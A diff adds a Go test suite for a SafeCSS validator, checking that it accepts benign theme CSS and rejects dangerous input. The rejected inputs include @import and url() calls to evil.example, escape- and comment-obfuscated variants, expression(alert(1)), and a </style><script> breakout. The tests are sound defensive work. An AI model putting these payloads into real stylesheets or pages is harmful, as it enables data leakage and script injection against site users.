@@ -1122,3 +1122,217 @@ func TestSafeTextNoNewLine(t *testing.T) {
 		}
 	})
 }
+
+func TestSafeCSS(t *testing.T) {
+	t.Parallel()
+
+	t.Run("valid - theme overrides with child combinators and tabs", func(t *testing.T) {
+		t.Parallel()
+
+		css := ":root {\n\t--gold-9: #2563eb;\n}\nheader > div > a:first-child { color: var(--gold-9); }"
+
+		err := SafeCSS(1024)(&css)
+		if err != nil {
+			t.Errorf("expected no error for valid CSS, got: %v", err)
+		}
+	})
+
+	t.Run("valid - empty string", func(t *testing.T) {
+		t.Parallel()
+
+		css := ""
+
+		err := SafeCSS(1024)(&css)
+		if err != nil {
+			t.Errorf("expected no error for empty CSS, got: %v", err)
+		}
+	})
+
+	t.Run("valid - nil pointer", func(t *testing.T) {
+		t.Parallel()
+
+		var css *string
+
+		err := SafeCSS(1024)(css)
+		if err != nil {
+			t.Errorf("expected no error for nil pointer, got: %v", err)
+		}
+	})
+
+	t.Run("invalid - exceeds max length", func(t *testing.T) {
+		t.Parallel()
+
+		css := strings.Repeat("a", 11)
+
+		err := SafeCSS(10)(&css)
+		if err == nil {
+			t.Fatal("expected validation error for exceeding max length")
+		}
+	})
+
+	t.Run("invalid - contains NUL byte", func(t *testing.T) {
+		t.Parallel()
+
+		css := "body { color: red;\x00 }"
+
+		err := SafeCSS(1024)(&css)
+		if err == nil {
+			t.Fatal("expected validation error for NUL byte")
+		}
+	})
+
+	t.Run("invalid - contains bidi override", func(t *testing.T) {
+		t.Parallel()
+
+		css := "body { /* \u202e */ color: red; }"
+
+		err := SafeCSS(1024)(&css)
+		if err == nil {
+			t.Fatal("expected validation error for bidi override")
+		}
+	})
+
+	t.Run("invalid - invalid UTF-8", func(t *testing.T) {
+		t.Parallel()
+
+		css := "body { content: \"\xff\"; }"
+
+		err := SafeCSS(1024)(&css)
+		if err == nil {
+			t.Fatal("expected validation error for invalid UTF-8")
+		}
+	})
+
+	t.Run("valid - media query, comments, gradients, and unicode content", func(t *testing.T) {
+		t.Parallel()
+
+		css := "/* Accent header */\n@media (min-width: 768px) {\n\theader > nav { background: linear-gradient(135deg, #091323, #101c30); }\n\t.arrow::after { content: \"→\"; }\n}"
+
+		err := SafeCSS(1024)(&css)
+		if err != nil {
+			t.Errorf("expected no error for valid CSS, got: %v", err)
+		}
+	})
+
+	t.Run("invalid - @import rule", func(t *testing.T) {
+		t.Parallel()
+
+		css := `@import "https://evil.example/a.css";`
+
+		if err := SafeCSS(1024)(&css); err == nil {
+			t.Fatal("expected validation error for @import")
+		}
+	})
+
+	t.Run("invalid - @charset rule", func(t *testing.T) {
+		t.Parallel()
+
+		css := `@charset "UTF-8";`
+
+		if err := SafeCSS(1024)(&css); err == nil {
+			t.Fatal("expected validation error for @charset")
+		}
+	})
+
+	t.Run("invalid - @namespace rule", func(t *testing.T) {
+		t.Parallel()
+
+		css := `@namespace svg url(http://www.w3.org/2000/svg);`
+
+		if err := SafeCSS(1024)(&css); err == nil {
+			t.Fatal("expected validation error for @namespace")
+		}
+	})
+
+	t.Run("invalid - src() function", func(t *testing.T) {
+		t.Parallel()
+
+		css := `body { background: src("x"); }`
+
+		if err := SafeCSS(1024)(&css); err == nil {
+			t.Fatal("expected validation error for src()")
+		}
+	})
+
+	t.Run("invalid - escape-obfuscated @import", func(t *testing.T) {
+		t.Parallel()
+
+		css := `@\69mport "https://evil.example/a.css";`
+
+		if err := SafeCSS(1024)(&css); err == nil {
+			t.Fatal("expected validation error for escaped @import")
+		}
+	})
+
+	t.Run("invalid - comment-obfuscated @import", func(t *testing.T) {
+		t.Parallel()
+
+		css := `@imp/**/ort "https://evil.example/a.css";`
+
+		if err := SafeCSS(1024)(&css); err == nil {
+			t.Fatal("expected validation error for comment-obfuscated @import")
+		}
+	})
+
+	t.Run("invalid - url() external fetch", func(t *testing.T) {
+		t.Parallel()
+
+		css := `body { background-image: url("https://evil.example/pixel.png"); }`
+
+		if err := SafeCSS(1024)(&css); err == nil {
+			t.Fatal("expected validation error for url()")
+		}
+	})
+
+	t.Run("invalid - escape-obfuscated url()", func(t *testing.T) {
+		t.Parallel()
+
+		css := `body { background: u\72l(https://evil.example/leak); }`
+
+		if err := SafeCSS(1024)(&css); err == nil {
+			t.Fatal("expected validation error for escaped url()")
+		}
+	})
+
+	t.Run("invalid - image-set() and expression()", func(t *testing.T) {
+		t.Parallel()
+
+		for _, css := range []string{
+			`body { background: image-set("a.png" 1x); }`,
+			`body { width: expression(alert(1)); }`,
+			`body { behavior: something; }`,
+			`body { -moz-binding: something; }`,
+		} {
+			if err := SafeCSS(1024)(&css); err == nil {
+				t.Errorf("expected validation error for %q", css)
+			}
+		}
+	})
+
+	t.Run("invalid - HTML style breakout", func(t *testing.T) {
+		t.Parallel()
+
+		for _, css := range []string{
+			`body { color: red; }</style><script>alert(1)</script>`,
+			`body { content: "</style>"; }`,
+			`<!-- comment -->`,
+		} {
+			if err := SafeCSS(1024)(&css); err == nil {
+				t.Errorf("expected validation error for %q", css)
+			}
+		}
+	})
+
+	t.Run("invalid - unclosed comment or string", func(t *testing.T) {
+		t.Parallel()
+
+		for _, css := range []string{
+			`body { color: red; } /* unclosed`,
+			`body { content: "unclosed; }`,
+		} {
+			if err := SafeCSS(1024)(&css); err == nil {
+				t.Errorf("expected validation error for %q", css)
+			}
+		}
+	})
+}
